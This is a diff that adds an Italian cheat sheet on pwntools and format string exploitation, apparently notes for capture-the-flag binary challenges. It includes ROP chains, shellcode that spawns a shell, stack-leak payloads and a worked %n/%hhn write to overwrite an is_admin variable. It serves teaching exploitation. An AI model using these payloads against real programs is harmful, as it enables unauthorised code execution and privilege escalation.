@@ -1,0 +1,141 @@
+================================================================================
+PWNTOOLS E FORMAT STRING
+================================================================================
+
+1. CYCLIC (TROVARE OFFSET)
+--------------------------------------------------------------------------------
+  Genera sequenza de Bruijn: ogni sottostringa di N byte è unica.
+
+    payload = cyclic(300)
+    p.sendline(payload)
+    # Dopo crash: offset = cyclic_find(p64(0x6261616b))
+
+  CLI:
+    pwn cyclic 200
+    pwn cyclic -l jaaa
+
+
+2. SETUP PWNTOOLS
+--------------------------------------------------------------------------------
+    from pwn import *
+    context.arch = 'amd64'
+    context.os = 'linux'
+    context.log_level = 'debug'
+    context.binary = ELF('./vuln')
+
+
+3. PACKING / UNPACKING
+--------------------------------------------------------------------------------
+  p8, p16, p32, p64  → pack little-endian
+  u8, u16, u32, u64  → unpack
+  flat({offset: p64(addr)})  → appiattisce payload
+
+
+4. TUBES (COMUNICAZIONE)
+--------------------------------------------------------------------------------
+  process('./vuln')     → locale
+  remote('host', port)  → TCP
+  ssh(...)              → SSH
+
+  Metodi:
+    send(data), sendline(data)
+    recv(n), recvline(), recvuntil(delimiter), recvall()
+    sendlineafter(b": ", payload)
+    interactive(), close()
+
+
+5. ELF
+--------------------------------------------------------------------------------
+    elf = ELF('./vuln')
+    elf.symbols['win']    → indirizzo funzione
+    elf.got['puts']       → GOT entry
+    elf.plt['system']     → PLT
+    elf.checksec()        → protezioni
+    elf.address = base    → bypass PIE
+    elf.search(b'/bin/sh')
+
+
+6. ROP
+--------------------------------------------------------------------------------
+    rop = ROP(elf)
+    rop.call('puts', [elf.got['puts']])
+    rop.call('win')
+    payload = flat({offset: rop.chain()})
+    rop.find_gadget(['pop rdi', 'ret'])
+
+
+7. SHELLCODE
+--------------------------------------------------------------------------------
+    shellcode = asm(shellcraft.sh())
+  Funziona solo se NX disabilitato (stack eseguibile).
+  Altrimenti: ROP chain o ret2libc.
+
+
+8. FORMAT STRING VULNERABILITY
+--------------------------------------------------------------------------------
+  printf(var) senza format string → legge argomenti dallo stack arbitrario.
+
+    char var[] = "ciao";
+    printf("%s", var);  // OK
+    printf(var);        // UB: legge stack!
+
+  Specifier utili:
+    %p  → stampa pointer hex
+    %s  → dereferenzia stringa
+    %n  → SCRIVE byte count in puntatore (killer!)
+    %x  → hex dump 32bit
+
+  %n dimensioni scrittura:
+    %7$n    → 4 byte (int*)
+    %7$hn   → 2 byte (short*)
+    %7$hhn  → 1 byte (char*) ← più preciso per exploit
+
+
+9. LEAK STACK
+--------------------------------------------------------------------------------
+  Payload: "%7$p".ljust(8, b'a') + b'z'*8
+  Itera for i in range(20): f"%{i}$p" per mappare stack.
+
+
+10. EXPLOIT FORMAT STRING (is_admin=1)
+--------------------------------------------------------------------------------
+  Obiettivo: scrivere 1 in variabile is_admin per leggere flag.
+
+  Fase 1 - Trova offset:
+    AAAA.%1$p.%2$p.%3$p...%10$p
+
+  Fase 2 - Scrivi valore:
+    %1000c%7$n  → scrive 1000 in 7° parametro (&is_admin)
+
+  Payload completo:
+    padding + p64(0x7fff1234) + b"%1000c%7$n"
+
+  Scrittura precisa byte-per-byte (%hhn):
+    payload  = p64(target+0) + p64(target+1) + p64(target+2) + p64(target+3)
+    payload += b"%230c%7$hhn%17c%8$hhn%42c%9$hhn%100c%10$hhn"
+
+
+11. DECODIFICA FLAG DA BUFFER
+--------------------------------------------------------------------------------
+    x = []  # input grezzo
+    y = []
+    for i in range(0, len(x), 17):
+        y.append(x[i+5])
+    flag = [(y[n] ^ (n*17)) % 256 for n in range(len(y))]
+    print(bytes(flag).decode())
+
+
+12. MINI CHEAT-SHEET
+--------------------------------------------------------------------------------
+  Offset     → cyclic + cyclic_find
+  Leak       → u64(leak.ljust(8, b'\x00'))
+  Payload    → flat(...)
+  Comunicaz. → sendlineafter / recvuntil
+  Binario    → ELF()
+  ROP        → ROP(elf)
+  Debug      → gdb.attach(p)
+
+  Errori classici:
+    ❌ recv() a caso → usa recvuntil()
+    ❌ Dimenticare .ljust(8, b'\x00') sui leak
+    ❌ Confondere stringhe e bytes (usa b'A' * 40)
